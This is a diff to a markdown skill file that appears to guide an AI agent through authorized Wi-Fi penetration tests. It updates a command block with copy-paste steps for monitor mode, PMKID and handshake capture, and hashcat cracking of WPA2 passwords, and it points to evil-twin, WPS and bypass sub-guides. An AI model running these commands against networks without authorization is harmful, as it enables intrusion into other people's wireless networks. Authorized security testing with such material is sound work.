@@ -1,7 +1,7 @@
 ---
 name: godmode-wifi
 description: "802.11 Wi-Fi attack-surface overview and entrypoint for authorized wireless assessments: standards (802.11a/b/g/n/ac/ax/be), 2.4/5/6 GHz bands and channels, security modes (Open/OWE, WEP, WPA/WPA2-PSK, WPA3-SAE, WPA/WPA2/WPA3-Enterprise 802.1X, WPS), frame types, and how MFP/802.11w changes the game. Routes you to the right godmode-wifi-* skill for recon, WPA2-PSK handshake/PMKID cracking, WPA3-SAE/Dragonblood, WPA-Enterprise evil-twin RADIUS, WPS Pixie Dust, or evil-twin/rogue-AP. Load this first when scoping any Wi-Fi/wireless engagement or when you need to pick the correct wireless sub-skill."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: wireless
 surface: "802.11 wireless networks"
@@ -78,6 +78,9 @@ sources:
   - title: "wifite2 (kimocoder fork) — automated Wi-Fi auditor"
     url: "https://github.com/kimocoder/wifite2"
     kind: tool
+  - title: "hcxdumptool example workflow (BPF scoping, rcascan, 7.x)"
+    url: "https://github.com/ZerBea/hcxdumptool/blob/master/docs/example.md"
+    kind: docs
 ---
 
 # Wi-Fi (802.11) — Attack Surface Overview & Router
@@ -201,7 +204,7 @@ sudo airodump-ng --band abg wlan0mon   # a=5GHz, b/g=2.4GHz; add 6GHz band if ad
 
 ## Command Arsenal
 
-Umbrella capture→crack pipeline and adapter/monitor-mode bring-up. The **exhaustive, per-tool, copy-paste set** — full aircrack-ng suite, hcxdumptool 6.3 flags, bettercap `wifi.*`, wifite2, kismet, hashcat modes, and the end-to-end pipelines per security mode — is in [`arsenal.md`](arsenal.md). Each sub-skill (`godmode-wifi-recon`, `godmode-wpa2-psk`, `godmode-wpa3-sae`, `godmode-wpa-enterprise`, `godmode-wps`) carries its own deeper arsenal.
+Umbrella capture→crack pipeline and adapter/monitor-mode bring-up. The **exhaustive, per-tool, copy-paste set** — full aircrack-ng suite, hcxdumptool 6.3+/7.x flags (BPF scoping), bettercap `wifi.*`, wifite2, kismet, hashcat modes, and the end-to-end pipelines per security mode — is in [`arsenal.md`](arsenal.md). `godmode-wpa2-psk`, `godmode-wpa3-sae`, `godmode-wpa-enterprise` and `godmode-wps` each carry their own deeper `arsenal.md`; `godmode-wifi-recon` and `godmode-evil-twin` keep everything in their SKILL.md.
 
 ```bash
 # --- 0. adapter + monitor mode (regulatory domain FIRST - sets legal channels/power) ---
@@ -214,9 +217,10 @@ sudo aireplay-ng --test wlan0mon         # MUST say "Injection is working!" befo
 sudo airodump-ng --band abg -w survey --wps --manufacturer wlan0mon
 
 # --- 2a. WPA2-PSK: client-less PMKID (quietest) -> hashcat 22000 ---
-sudo hcxdumptool -i wlan0mon -w pmkid.pcapng --rds=1          # restrict to in-scope BSSIDs!
+sudo airmon-ng stop wlan0mon      # hcxdumptool manages the card itself (plain iface, no airmon)
+sudo hcxdumptool -i wlan0 -c 6a --rds=1 --bpf=scope.bpf -w pmkid.pcapng   # scope.bpf from --bpfc
 hcxpcapngtool -o hash.hc22000 pmkid.pcapng
-hashcat -m 22000 hash.hc22000 rockyou.txt -r rules/best64.rule
+hashcat -m 22000 hash.hc22000 rockyou.txt -r rules/best66.rule   # best64.rule before hashcat 7.0
 
 # --- 2b. WPA2-PSK: 4-way handshake (passive, or ONE targeted deauth if permitted) ---
 sudo airodump-ng -c <CH> --bssid <BSSID> -w cap wlan0mon
@@ -303,3 +307,4 @@ sudo airodump-ng --band abg wlan0mon            # classify ENC/AUTH per target
 - Framing Frames / MacStealer — CVE-2022-47522, USENIX Sec '23 — https://www.usenix.org/conference/usenixsecurity23/presentation/schepers
 - KRACK (Vanhoef, 2017) — https://www.krackattacks.com/
 - Full command arsenal: [`arsenal.md`](arsenal.md) · Cross-cutting bypass/OPSEC: [`bypasses.md`](bypasses.md)
+- hcxdumptool example workflow (BPF scoping, rcascan, 7.x) — https://github.com/ZerBea/hcxdumptool/blob/master/docs/example.md
